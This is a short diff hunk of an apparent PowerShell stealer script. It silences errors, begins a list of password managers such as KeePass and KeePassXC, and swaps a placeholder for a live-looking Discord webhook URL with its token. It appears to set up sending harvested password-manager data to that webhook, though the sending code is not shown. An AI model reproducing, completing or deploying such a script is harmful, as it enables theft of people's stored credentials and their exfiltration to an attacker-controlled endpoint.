@@ -5,7 +5,8 @@ $ErrorActionPreference = "SilentlyContinue"
 # ===== CONFIG =====
 $results = @()
 
-$WebhookUrl = "WEBHOOK_URL_PLACEHOLDER"
+$WebhookUrl = " https://discord.com/api/webhooks/1578077467149602828/jbJgVZ0uvqSxAHhE9GJjnq2Z3cYuwLSut9EGMMg5GWdXCN8Ls6clpwKkhzsSQRJjVK-3
+"
 
 $PasswordManagers = @(
     # KeePass / KeePassXC
